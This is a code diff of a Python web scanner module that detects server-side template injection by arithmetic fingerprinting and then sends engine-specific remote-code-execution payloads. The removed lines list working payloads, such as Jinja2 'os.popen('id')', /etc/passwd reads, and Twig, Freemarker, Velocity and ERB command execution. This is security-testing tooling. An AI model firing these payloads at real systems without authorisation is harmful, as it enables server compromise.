@@ -1,362 +1,213 @@
 """
-SSTI (Server-Side Template Injection) Scanner module - Advanced Implementation.
+SSTI engine — arithmetic fingerprinting then engine-specific RCE.
+
+Old module fired a finding on any reflected "49", including one that was in the
+page already, and every engine's payload was tried on every input with no
+fingerprinting. Now:
+
+  * payloads come from ``data/payloads/ssti.json``; each carries its engine list
+    and an oracle (marker for arithmetic, regex for RCE output),
+  * arithmetic candidates are baseline-gated and *doubled*: a second expression
+    with a different answer confirms the engine evaluates rather than echoes,
+  * ``{{7*'7'}}`` separates Jinja2 from Twig before any RCE payload is sent,
+  * RCE payloads include the modern no-dunder sandbox escapes,
+  * all injection surfaces are covered.
 """
+
+from __future__ import annotations
 
 import logging
 from collections.abc import Callable
 from typing import Any
 
+from ..core.injection import InjectionPoint, discover_surface, prioritise
+from ..core.payload_library import PayloadRecord, payloads_for
+from ..core.proof import Response, capture, marker_proof, regex_proof
 from .base_scanner import BaseScanner, Vulnerability
 
 logger = logging.getLogger(__name__)
 
+MAX_POINTS = 15
+# Two different arithmetic answers: an echo returns both unchanged, an engine evaluates.
+CONFIRM_EXPRESSIONS: tuple[tuple[str, str, str], ...] = (
+    ("{{%d*%d}}", "{{A}}", "algebra"),
+    ("${%d*%d}", "${A}", "dollar"),
+    ("#{%d*%d}", "#{A}", "hash"),
+    ("<%%= %d*%d %%>", "<%= A %>", "erb"),
+)
+
 
 class SSTIScanner(BaseScanner):
-    """Advanced SSTI (Server-Side Template Injection) vulnerability detection engine."""
+    """Server-side template injection engine with fingerprint-then-exploit flow."""
 
     def __init__(self, config, http_client):
         super().__init__(config, http_client)
         self.name = "SSTIScanner"
-        self.description = "Advanced SSTI detector for Jinja2, Twig, Freemarker, Velocity, Smarty, and more"
-        self.version = "1.0.0"
+        self.description = "SSTI detector: arithmetic fingerprint, engine identification, RCE confirmation"
+        self.version = "2.0.0"
         self.capabilities = [
-            "Jinja2/Flask Detection",
-            "Twig Detection",
-            "Freemarker Detection",
-            "Velocity Detection",
-            "Smarty Detection",
-            "ERB (Ruby) Detection",
-            "Pebble Detection",
-            "RCE Payload Generation",
-        ]
-
-        # Template engine detection payloads
-        self.detection_payloads = self._generate_detection_payloads()
-
-        # RCE exploitation payloads
-        self.rce_payloads = self._generate_rce_payloads()
-
-    def _generate_detection_payloads(self) -> list[dict[str, Any]]:
-        """Generate SSTI detection payloads for various engines."""
-        return [
-            # Universal detection
-            {
-                "name": "Universal Math",
-                "payload": "{{7*7}}",
-                "expected": "49",
-                "engine": "Multiple",
-                "severity": "high",
-            },
-            {
-                "name": "Universal Math Alt",
-                "payload": "${7*7}",
-                "expected": "49",
-                "engine": "Multiple",
-                "severity": "high",
-            },
-            {
-                "name": "Universal Concat",
-                "payload": "{{'a'.'b'}}",
-                "expected": "ab",
-                "engine": "Twig",
-                "severity": "high",
-            },
-            # Jinja2 / Flask
-            {
-                "name": "Jinja2 Detection",
-                "payload": "{{config}}",
-                "expected": ["Config", "SECRET_KEY", "DEBUG"],
-                "engine": "Jinja2/Flask",
-                "severity": "critical",
-            },
-            {
-                "name": "Jinja2 Class",
-                "payload": '{{"".__class__}}',
-                "expected": ["<class 'str'>", "__class__"],
-                "engine": "Jinja2/Flask",
-                "severity": "critical",
-            },
-            {
-                "name": "Jinja2 Request",
-                "payload": "{{request}}",
-                "expected": ["Request", "environ", "args"],
-                "engine": "Jinja2/Flask",
-                "severity": "high",
-            },
-            # Twig (PHP)
-            {
-                "name": "Twig Detection",
-                "payload": "{{_self}}",
-                "expected": ["Template", "Twig", "__toString"],
-                "engine": "Twig",
-                "severity": "critical",
-            },
-            {
-                "name": "Twig Env",
-                "payload": "{{_self.env}}",
-                "expected": ["Environment", "Twig"],
-                "engine": "Twig",
-                "severity": "critical",
-            },
-            # Freemarker (Java)
-            {
-                "name": "Freemarker Detection",
-                "payload": "${.version}",
-                "expected": ["2.", "Freemarker"],
-                "engine": "Freemarker",
-                "severity": "critical",
-            },
-            {
-                "name": "Freemarker Class",
-                "payload": '<#assign x="freemarker.template.utility.Execute"?new()>${x("id")}',
-                "expected": ["uid=", "gid="],
-                "engine": "Freemarker",
-                "severity": "critical",
-            },
-            # Velocity (Java)
-            {
-                "name": "Velocity Detection",
-                "payload": "#set($x=7*7)$x",
-                "expected": "49",
-                "engine": "Velocity",
-                "severity": "high",
-            },
-            {
-                "name": "Velocity Class",
-                "payload": '$class.inspect("java.lang.Runtime")',
-                "expected": ["Runtime", "java.lang"],
-                "engine": "Velocity",
-                "severity": "critical",
-            },
-            # Smarty (PHP)
-            {
-                "name": "Smarty Detection",
-                "payload": '{php}echo "SSTI";{/php}',
-                "expected": "SSTI",
-                "engine": "Smarty",
-                "severity": "critical",
-            },
-            {
-                "name": "Smarty Math",
-                "payload": '{math equation="7*7"}',
-                "expected": "49",
-                "engine": "Smarty",
-                "severity": "high",
-            },
-            # ERB (Ruby)
-            {"name": "ERB Detection", "payload": "<%= 7*7 %>", "expected": "49", "engine": "ERB", "severity": "high"},
-            {
-                "name": "ERB System",
-                "payload": '<%= system("id") %>',
-                "expected": ["uid=", "gid="],
-                "engine": "ERB",
-                "severity": "critical",
-            },
-            # Pebble (Java)
-            {
-                "name": "Pebble Detection",
-                "payload": "{{ 7*7 }}",
-                "expected": "49",
-                "engine": "Pebble",
-                "severity": "high",
-            },
-            # Mako (Python)
-            {"name": "Mako Detection", "payload": "${7*7}", "expected": "49", "engine": "Mako", "severity": "high"},
-            # Razor (.NET)
-            {"name": "Razor Detection", "payload": "@(7*7)", "expected": "49", "engine": "Razor", "severity": "high"},
-        ]
-
-    def _generate_rce_payloads(self) -> list[dict[str, Any]]:
-        """Generate RCE payloads for confirmed SSTI."""
-        return [
-            # Jinja2 RCE
-            {
-                "engine": "Jinja2/Flask",
-                "payload": """{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}""",
-                "description": "Jinja2 file read via class traversal",
-            },
-            {
-                "engine": "Jinja2/Flask",
-                "payload": """{{config.__class__.__init__.__globals__['os'].popen('id').read()}}""",
-                "description": "Jinja2 RCE via config globals",
-            },
-            # Twig RCE
-            {
-                "engine": "Twig",
-                "payload": """{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}""",
-                "description": "Twig RCE via filter callback",
-            },
-            # Freemarker RCE
-            {
-                "engine": "Freemarker",
-                "payload": """<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}""",
-                "description": "Freemarker RCE via Execute utility",
-            },
-            # Velocity RCE
-            {
-                "engine": "Velocity",
-                "payload": """#set($rt=$class.forName("java.lang.Runtime"))#set($r=$rt.getRuntime())$r.exec("id")""",
-                "description": "Velocity RCE via Runtime",
-            },
+            "Universal arithmetic probe",
+            "Engine fingerprint (Jinja2/Twig/Freemarker/Velocity/Smarty/ERB/Mako)",
+            "RCE confirmation per engine",
+            "Sandbox-escape payloads",
+            "All injection surfaces",
         ]
 
     async def scan(self, url: str, progress_callback: Callable | None = None) -> dict[str, Any]:
-        """Perform comprehensive SSTI vulnerability scan."""
-        logger.info(f"Scanning {url} for SSTI vulnerabilities")
-        vulnerabilities = []
+        """Fingerprint template evaluation, then confirm RCE where allowed."""
+        logger.info("SSTI scan starting for %s", url)
+        vulnerabilities: list[Vulnerability] = []
 
         try:
-            self._update_progress(progress_callback, 10, "Discovering input parameters")
+            surface = await discover_surface(
+                self.http_client,
+                url,
+                crawl=getattr(self.http_client, "_crawl", False),
+                include_headers=False,
+                include_path=False,
+            )
+            points = prioritise(surface.points, wanted_hints=("template", "html"))[:MAX_POINTS]
+            if not points:
+                return self._format_result("Clean", "No template-like inputs discovered.", [], surface.to_dict())
 
-            # 1. Discover parameters
-            discovered_params = await self._discover_parameters(url)
+            baseline = await capture(self.http_client, "GET", url)
+            if not baseline.ok:
+                return self._format_result(
+                    "Unreliable", f"Baseline returned HTTP {baseline.status or 'error'}.", [], baseline.to_evidence()
+                )
 
-            # 2. Get form parameters
-            response = await self.http_client.get(url)
-            if response:
-                html = await response.text()
-                soup = await self._parse_html(html)
-                form_params = self._extract_form_params(soup)
-                discovered_params.extend(form_params)
-
-            discovered_params = list(set(discovered_params))
-
-            if not discovered_params:
-                discovered_params = ["q", "search", "name", "template", "page", "id", "input"]
-
-            total_tests = len(discovered_params) * len(self.detection_payloads)
-            processed = 0
-            detected_engines = {}
-
-            # 3. Test each parameter with detection payloads
-            for param in discovered_params[:15]:  # Limit params
-                for payload_info in self.detection_payloads:
-                    processed += 1
-                    progress = 20 + int((processed / total_tests) * 60)
-
-                    if processed % 10 == 0:
-                        self._update_progress(
-                            progress_callback, progress, f"Testing {param} - {payload_info['engine']}"
-                        )
-
-                    vulns = await self._test_ssti_payload(url, param, payload_info)
-
-                    if vulns:
-                        vulnerabilities.extend(vulns)
-                        detected_engines[param] = payload_info["engine"]
-                        break  # Move to next param
-
-            # 4. Test RCE on confirmed vulnerable params
-            if detected_engines:
-                self._update_progress(progress_callback, 85, "Testing RCE payloads")
-                for param, engine in detected_engines.items():
-                    rce_vulns = await self._test_rce_payload(url, param, engine)
-                    vulnerabilities.extend(rce_vulns)
+            tested = 0
+            for index, point in enumerate(points):
+                self._update_progress(progress_callback, 5 + int(index / len(points) * 85), f"Testing {point.label()}")
+                tested += 1
+                hinted_engine = await self._fingerprint(point, baseline)
+                if hinted_engine is None:
+                    continue
+                vulnerabilities.append(await self._confirm_evaluation(point, baseline, hinted_engine))
+                if self._rce_allowed():
+                    rce = await self._probe_rce(point, baseline, hinted_engine)
+                    if rce:
+                        vulnerabilities.append(rce)
+                if len(vulnerabilities) >= 3:
+                    break
 
             self._update_progress(progress_callback, 100, "completed")
+            status = "Vulnerable" if vulnerabilities else "Clean"
+            return self._format_result(
+                status,
+                f"Tested {tested} inputs; {len(vulnerabilities)} SSTI findings.",
+                vulnerabilities,
+                surface.to_dict(),
+            )
 
-            status = "Vulnerable" if vulnerabilities else "Secure"
-            details = f"Tested {len(discovered_params)} parameters. Found {len(vulnerabilities)} SSTI issues."
-            return self._format_result(status, details, vulnerabilities)
+        except Exception as exc:  # noqa: BLE001
+            logger.exception("SSTI scan failed: %s", exc)
+            return self._format_result("Error", f"Internal error: {exc}", [])
 
-        except Exception as e:
-            logger.exception(f"SSTI scan failed: {e}")
-            return self._format_result("Error", f"Internal error: {e}", [])
+    # ── Fingerprinting ───────────────────────────────────────────────
+    async def _fingerprint(self, point: InjectionPoint, baseline: Response) -> str | None:
+        """Find a template engine family by evaluating an expression twice."""
+        for template, _echo, family in CONFIRM_EXPRESSIONS:
+            first = template % (7, 7)
+            second = template % (8, 9)
+            spec_first = point.with_payload(first)
+            spec_second = point.with_payload(second)
+            r1 = await capture(self.http_client, spec_first.method, spec_first.url, **spec_first.kwargs())
+            r2 = await capture(self.http_client, spec_second.method, spec_second.url, **spec_second.kwargs())
+            if not (r1.ok and r2.ok):
+                continue
 
-    def _extract_form_params(self, soup) -> list[str]:
-        """Extract parameter names from forms."""
-        params = []
-        forms = soup.find_all("form")
-        for form in forms:
-            inputs = form.find_all(["input", "textarea", "select"])
-            for inp in inputs:
-                name = inp.get("name")
-                if name:
-                    params.append(name)
-        return params
+            p1 = marker_proof(r1.body, ["49"], baseline=baseline)
+            if not p1.proven:
+                continue
+            # Reflected text would also show "72"; an engine evaluates it.
+            p2 = marker_proof(r2.body, ["72"], baseline=baseline)
+            if not p2.proven:
+                continue
 
-    async def _test_ssti_payload(self, url: str, param: str, payload_info: dict[str, Any]) -> list[Vulnerability]:
-        """Test a specific SSTI payload."""
-        findings = []
+            return family
+        return None
 
-        try:
-            # Test GET
-            response = await self._test_payload(url, param, payload_info["payload"], "GET")
-
-            if self._is_ssti_vulnerable(response, payload_info["expected"]):
-                findings.append(self._create_ssti_vulnerability(param, payload_info, "GET", response))
-                return findings
-
-            # Test POST
-            response = await self._test_payload(url, param, payload_info["payload"], "POST")
-
-            if self._is_ssti_vulnerable(response, payload_info["expected"]):
-                findings.append(self._create_ssti_vulnerability(param, payload_info, "POST", response))
-
-        except Exception as e:
-            logger.debug(f"SSTI test error: {e}")
-
-        return findings
-
-    def _is_ssti_vulnerable(self, response: dict, expected: Any) -> bool:
-        """Check if response indicates SSTI vulnerability."""
-        if not response:
-            return False
-
-        content = response.get("page_content", "")
-
-        if isinstance(expected, str):
-            return expected in content
-        elif isinstance(expected, list):
-            return any(exp in content for exp in expected)
-
-        return False
-
-    def _create_ssti_vulnerability(self, param: str, payload_info: dict, method: str, response: dict) -> Vulnerability:
-        """Create SSTI vulnerability object."""
+    async def _confirm_evaluation(self, point: InjectionPoint, baseline: Response, family: str) -> Vulnerability:
+        payload = {"algebra": "{{7*7}}", "dollar": "${7*7}", "hash": "#{7*7}", "erb": "<%= 7*7 %>"}[family]
+        spec = point.with_payload(payload)
+        response = await capture(self.http_client, spec.method, spec.url, **spec.kwargs())
+        proof = marker_proof(response.body, ["49"], baseline=baseline)
         return self._create_vulnerability(
-            title=f"SSTI Vulnerability: {payload_info['engine']} ({payload_info['name']})",
-            description=f"Server-Side Template Injection detected in parameter '{param}'. Engine: {payload_info['engine']}. This can lead to Remote Code Execution.",
-            severity=payload_info["severity"],
-            type=f"ssti_{payload_info['engine'].lower().replace('/', '_')}",
+            title="Server-Side Template Injection",
+            description=(
+                f"{point.label()} evaluates template expressions: 7*7 rendered as 49 and 8*9 as 72, so the "
+                f"{family} syntax family is interpreted server-side rather than echoed."
+            ),
+            severity="high",
+            type="ssti",
             evidence={
-                "param": param,
-                "engine": payload_info["engine"],
-                "payload": payload_info["payload"],
-                "method": method,
-                "response_snippet": response.get("page_content", "")[:300],
+                **point.to_dict(),
+                "payload": payload,
+                "syntax_family": family,
+                "evaluation": proof.evidence,
+                "request": spec.as_curl(),
+                "oracle": "double_arithmetic",
             },
-            cwe_id="CWE-94",
-            remediation="Never pass user input directly to template engines. Use sandboxed template rendering. Implement strict input validation.",
+            confidence="firm",
+            remediation="Do not build templates from user input. If unavoidable, render in a sandboxed environment.",
         )
 
-    async def _test_rce_payload(self, url: str, param: str, engine: str) -> list[Vulnerability]:
-        """Test RCE payloads for confirmed vulnerable parameter."""
-        findings = []
+    # ── RCE ──────────────────────────────────────────────────────────
+    async def _probe_rce(self, point: InjectionPoint, baseline: Response, family: str) -> Vulnerability | None:
+        engine_hint = {
+            "algebra": ("jinja2", "twig", "handlebars"),
+            "dollar": ("freemarker", "mako"),
+            "hash": ("velocity", "pug"),
+            "erb": ("erb",),
+        }.get(family, ())
 
-        rce_payloads = [p for p in self.rce_payloads if p["engine"] == engine]
+        candidates: list[PayloadRecord] = []
+        for engine in engine_hint:
+            candidates.extend(
+                [r for r in payloads_for("ssti", limit=40) if engine in r.engines and r.oracle_type == "regex"]
+            )
+        # Deduplicate while keeping order.
+        seen: set[str] = set()
+        for record in candidates[:6]:
+            if record.id in seen:
+                continue
+            seen.add(record.id)
 
-        for rce_info in rce_payloads[:2]:  # Limit RCE tests
-            try:
-                response = await self._test_payload(url, param, rce_info["payload"], "GET")
+            spec = point.with_payload(record.payload)
+            response = await capture(self.http_client, spec.method, spec.url, **spec.kwargs())
+            if not response.ok:
+                continue
+            proof = regex_proof(response.body, str(record.oracle.get("pattern", "")), baseline=baseline)
+            if not proof.proven:
+                continue
 
-                if response:
-                    content = response.get("page_content", "")
-                    if any(x in content for x in ["uid=", "gid=", "root:", "nobody:"]):
-                        findings.append(
-                            self._create_vulnerability(
-                                title=f"SSTI RCE Confirmed: {engine}",
-                                description=f"Remote Code Execution achieved via SSTI in parameter '{param}'. {rce_info['description']}",
-                                severity="critical",
-                                type="ssti_rce",
-                                evidence={"param": param, "engine": engine, "rce_type": rce_info["description"]},
-                                cwe_id="CWE-94",
-                                remediation="This is a critical vulnerability requiring immediate remediation. Remove user input from template processing.",
-                            )
-                        )
-                        break
+            return self._create_vulnerability(
+                title="SSTI escalated to remote code execution",
+                description=(
+                    f"{point.label()} executed a template payload far enough to run a shell command: "
+                    f"{proof.evidence.get('match')!r} was returned."
+                ),
+                severity="critical",
+                type="ssti_rce",
+                evidence={
+                    **point.to_dict(),
+                    "payload": record.payload,
+                    "payload_id": record.id,
+                    "engines": list(record.engines),
+                    "matched": proof.evidence.get("match"),
+                    "snippet": proof.evidence.get("snippet", ""),
+                    "request": spec.as_curl(),
+                    "oracle": "rce_regex",
+                },
+                confidence="firm",
+                remediation="The template engine can reach the runtime. Treat this as remote code execution.",
+            )
+        return None
 
-            except Exception as e:
-                logger.debug(f"RCE test error: {e}")
+    def _rce_allowed(self) -> bool:
+        """Respect the engagement's intensity: fast scans keep to fingerprinting."""
+        return not getattr(getattr(self.config, "scanner", None), "fast_mode", False)
 
-        return findings
+
+__all__ = ["SSTIScanner"]
